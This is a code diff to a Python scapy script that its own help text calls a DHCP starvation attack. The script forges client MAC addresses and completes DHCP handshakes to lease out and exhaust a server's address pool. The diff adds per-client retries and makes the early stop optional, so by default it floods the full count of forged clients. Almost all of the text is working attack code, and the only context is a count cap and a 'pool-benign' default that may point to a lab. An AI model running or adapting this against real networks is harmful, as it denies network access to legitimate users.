@@ -65,61 +65,67 @@ def forged_mac(index):
     return ATTACK_MAC_FMT % ((index >> 8) & 0xff, index & 0xff)
 
 
-def grab(mac, timeout):
-    """One forged DORA.  Returns the leased IP, or None if the server refused."""
+def grab(mac, timeout, retries):
+    """Forged DORA for one client, retried a few times to absorb the scapy
+    send/sniff race on fast broadcast replies.  Returns the leased IP, or None
+    if the server never completed the handshake (e.g. the pool is empty)."""
     chaddr = mac2str(mac)
-    xid = random.getrandbits(32)
     base = (Ether(src=mac, dst="ff:ff:ff:ff:ff:ff") /
             IP(src="0.0.0.0", dst="255.255.255.255") /
             UDP(sport=68, dport=67))
 
-    discover = base / BOOTP(chaddr=chaddr, xid=xid, flags=0x8000) / DHCP(
-        options=[("message-type", "discover"), "end"])
-    offer = srp1(discover, iface=IFACE, timeout=timeout, verbose=0)
-    if offer is None or DHCP not in offer or get_opt(offer, "message-type") != DHCP_OFFER:
-        return None   # no address available -> pool likely drained
+    for _ in range(retries + 1):
+        xid = random.getrandbits(32)
+        discover = base / BOOTP(chaddr=chaddr, xid=xid, flags=0x8000) / DHCP(
+            options=[("message-type", "discover"), "end"])
+        offer = srp1(discover, iface=IFACE, timeout=timeout, verbose=0)
+        if offer is None or DHCP not in offer or get_opt(offer, "message-type") != DHCP_OFFER:
+            continue   # no offer captured -> retry (missed reply, or pool empty)
 
-    offered_ip = offer[BOOTP].yiaddr
-    server_id = get_opt(offer, "server_id")
-    request = base / BOOTP(chaddr=chaddr, xid=xid, flags=0x8000) / DHCP(
-        options=[("message-type", "request"),
-                 ("requested_addr", offered_ip),
-                 ("server_id", server_id),
-                 "end"])
-    reply = srp1(request, iface=IFACE, timeout=timeout, verbose=0)
-    if reply is None or DHCP not in reply or get_opt(reply, "message-type") != DHCP_ACK:
-        return None
-    return reply[BOOTP].yiaddr
+        offered_ip = offer[BOOTP].yiaddr
+        server_id = get_opt(offer, "server_id")
+        request = base / BOOTP(chaddr=chaddr, xid=xid, flags=0x8000) / DHCP(
+            options=[("message-type", "request"),
+                     ("requested_addr", offered_ip),
+                     ("server_id", server_id),
+                     "end"])
+        reply = srp1(request, iface=IFACE, timeout=timeout, verbose=0)
+        if reply is not None and DHCP in reply and get_opt(reply, "message-type") == DHCP_ACK:
+            return reply[BOOTP].yiaddr
+        # offer seen but no ACK -> retry
+    return None
 
 
 def main():
     parser = argparse.ArgumentParser(description="DHCP starvation attack (capped)")
     parser.add_argument("-c", "--count", type=int, default=DEFAULT_COUNT,
-                        help="addresses to capture (default %d = pool-benign+margin)" % DEFAULT_COUNT)
+                        help="forged clients to attempt (default %d = pool-benign+margin)" % DEFAULT_COUNT)
     parser.add_argument("--gap", type=float, default=0.0,
                         help="seconds between forged clients (default 0, as fast as the server allows)")
     parser.add_argument("--timeout", type=float, default=3.0,
                         help="seconds to wait for each server reply (default 3)")
-    parser.add_argument("--drain-streak", type=int, default=6,
-                        help="consecutive refusals that mean the pool is empty -> stop (default 6)")
+    parser.add_argument("--retries", type=int, default=2,
+                        help="retries per forged client to absorb missed replies (default 2)")
+    parser.add_argument("--stop-when-drained", action="store_true",
+                        help="stop early once DRAIN_STREAK clients in a row get no lease")
+    parser.add_argument("--drain-streak", type=int, default=8,
+                        help="with --stop-when-drained, consecutive failures meaning empty pool (default 8)")
     args = parser.parse_args()
 
     if not 1 <= args.count <= 65534:
         parser.error("--count out of range")
 
     conf.checkIPaddr = False
-    log("starting DHCP starvation: target %d addresses" % args.count)
-    # Safety bound so the attack is always finite even if the server never
-    # cleanly signals drain; generous enough to absorb offer/ping-check races.
-    attempt_cap = args.count * 3 + args.drain_streak
+    log("starting DHCP starvation: %d forged clients (retries=%d)" % (args.count, args.retries))
+    # By default we attempt the full capped count: the server logs every
+    # DISCOVER regardless of whether we win the reply race, so the flood (and
+    # the resulting pool exhaustion) does not depend on capturing each OFFER.
     captured = []
     refused = 0
-    streak = 0   # consecutive refusals; a run of these means the pool is empty
-    i = 0
-    while len(captured) < args.count and i < attempt_cap:
-        i += 1
+    streak = 0
+    for i in range(1, args.count + 1):
         mac = forged_mac(i)
-        ip = grab(mac, args.timeout)
+        ip = grab(mac, args.timeout, args.retries)
         if ip is not None:
             captured.append(ip)
             streak = 0
@@ -127,13 +133,13 @@ def main():
         else:
             refused += 1
             streak += 1
-            log("%s: no address (server refused, streak %d)" % (mac, streak))
-            if streak >= args.drain_streak:
-                log("pool appears drained (%d consecutive refusals)" % streak)
+            log("%s: no lease (streak %d)" % (mac, streak))
+            if args.stop_when_drained and streak >= args.drain_streak:
+                log("pool appears drained (%d consecutive failures)" % streak)
                 break
         if args.gap:
             time.sleep(args.gap)
-    log("done: %d addresses held, %d refused, %d attempts" % (len(captured), refused, i))
+    log("done: %d addresses held, %d failed, %d forged clients" % (len(captured), refused, len(captured) + refused))
     return 0 if captured else 1
 
 
